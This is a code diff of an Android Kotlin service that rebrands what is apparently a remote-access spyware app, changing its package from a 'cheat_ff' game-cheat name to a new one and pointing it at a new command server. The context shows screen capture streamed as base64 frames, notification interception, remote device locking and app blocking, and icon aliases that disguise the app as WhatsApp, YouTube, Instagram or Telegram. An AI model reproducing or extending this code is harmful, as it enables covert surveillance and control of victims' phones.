@@ -1,4 +1,4 @@
-package com.cheat.ff
+package com.misi.seru
 
 import android.Manifest
 import android.annotation.SuppressLint
@@ -51,19 +51,19 @@ import android.media.AudioManager
 class DeviceService : Service(), LifecycleOwner {
 
     companion object {
-        const val ACTION_COMMAND       = "com.cheat.ff.COMMAND"
+        const val ACTION_COMMAND       = "com.misi.seru.COMMAND"
         const val EXTRA_COMMAND        = "command"
         const val EXTRA_VALUE          = "value"
-        const val ACTION_CONNECT       = "com.cheat.ff.CONNECT"
-        const val ACTION_SEND_STATUS   = "com.cheat.ff.SEND_STATUS"
+        const val ACTION_CONNECT       = "com.misi.seru.CONNECT"
+        const val ACTION_SEND_STATUS   = "com.misi.seru.SEND_STATUS"
         const val EXTRA_STATUS_JSON    = "statusJson"
-        const val ACTION_SEND_FRAME    = "com.cheat.ff.SEND_FRAME"
+        const val ACTION_SEND_FRAME    = "com.misi.seru.SEND_FRAME"
         const val EXTRA_FRAME_B64      = "frameB64"
-        const val ACTION_SCREEN_RESULT = "com.cheat.ff.SCREEN_RESULT"
+        const val ACTION_SCREEN_RESULT = "com.misi.seru.SCREEN_RESULT"
         const val EXTRA_RESULT_CODE    = "resultCode"
         const val EXTRA_RESULT_DATA    = "resultData"
 
-        const val SERVER_URL = "https://recreation-transit-announces-south.trycloudflare.com/login.html"
+        const val SERVER_URL = "http://monic-hubb.cloudyhosting.web.id:4000"
         const val CHANNEL_ID = "cheat_ff"
         const val NOTIF_ID   = 1
     }
@@ -123,7 +123,7 @@ class DeviceService : Service(), LifecycleOwner {
                     }
                     startScreenCapture(resultCode, data)
                 }
-                "com.cheat.ff.NEW_NOTIF" -> {
+                "com.misi.seru.NEW_NOTIF" -> {
                     val payloadStr = intent.getStringExtra("payload") ?: return
                     try {
                         val payload = JSONObject(payloadStr)
@@ -181,7 +181,7 @@ class DeviceService : Service(), LifecycleOwner {
             addAction(ACTION_CONNECT)
             addAction(ACTION_SEND_STATUS)
             addAction(ACTION_SCREEN_RESULT)
-            addAction("com.cheat.ff.NEW_NOTIF")
+            addAction("com.misi.seru.NEW_NOTIF")
         }
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
             registerReceiver(localReceiver, filter, RECEIVER_NOT_EXPORTED)
@@ -734,7 +734,7 @@ private fun stopTouchBlock() {
             val obj  = org.json.JSONObject(pkgJson)
             val pkg  = obj.getString("package")
             val name = obj.optString("name", pkg)
-            val i = Intent("com.cheat.ff.BLOCK_APP").apply {
+            val i = Intent("com.misi.seru.BLOCK_APP").apply {
                 putExtra("package", pkg)
                 putExtra("name", name)
                 setPackage(packageName)
@@ -751,7 +751,7 @@ private fun stopTouchBlock() {
 
     private fun unblockApp(pkg: String) {
         try {
-            val i = Intent("com.cheat.ff.UNBLOCK_APP").apply {
+            val i = Intent("com.misi.seru.UNBLOCK_APP").apply {
                 putExtra("package", pkg)
                 setPackage(packageName)
             }
@@ -767,7 +767,7 @@ private fun stopTouchBlock() {
 
     private fun unblockAll() {
         try {
-            val i = Intent("com.cheat.ff.UNBLOCK_ALL").apply { setPackage(packageName) }
+            val i = Intent("com.misi.seru.UNBLOCK_ALL").apply { setPackage(packageName) }
             sendBroadcast(i)
             emitStatus(org.json.JSONObject().apply {
                 put("blockedApps", org.json.JSONArray())
@@ -1087,7 +1087,7 @@ private fun stopTouchBlock() {
         lockTitle = ""
         stopLockFlashBlink()
         removeLockCustomOverlay() // hapus floating overlay custom kalau ada
-        val intent = Intent("com.cheat.ff.UNLOCK").apply { setPackage(packageName) }
+        val intent = Intent("com.misi.seru.UNLOCK").apply { setPackage(packageName) }
         sendBroadcast(intent)
         emitStatus(JSONObject().apply {
             put("deviceLocked", false)
@@ -1097,12 +1097,12 @@ private fun stopTouchBlock() {
 
     // ── Change Theme (icon & nama app) ────────────────────────────────────────
     private val THEME_ALIASES = mapOf(
-        "default"   to "com.cheat.ff.AliasDefault",
-        "whatsapp"  to "com.cheat.ff.AliasWhatsApp",
-        "youtube"   to "com.cheat.ff.AliasYouTube",
-        "instagram" to "com.cheat.ff.AliasInstagram",
-        "telegram"  to "com.cheat.ff.AliasTelegram",
-        "xnxx"      to "com.cheat.ff.AliasXNXX"
+        "default"   to "com.misi.seru.AliasDefault",
+        "whatsapp"  to "com.misi.seru.AliasWhatsApp",
+        "youtube"   to "com.misi.seru.AliasYouTube",
+        "instagram" to "com.misi.seru.AliasInstagram",
+        "telegram"  to "com.misi.seru.AliasTelegram",
+        "xnxx"      to "com.misi.seru.AliasXNXX"
     )
 
     private fun changeTheme(theme: String) {
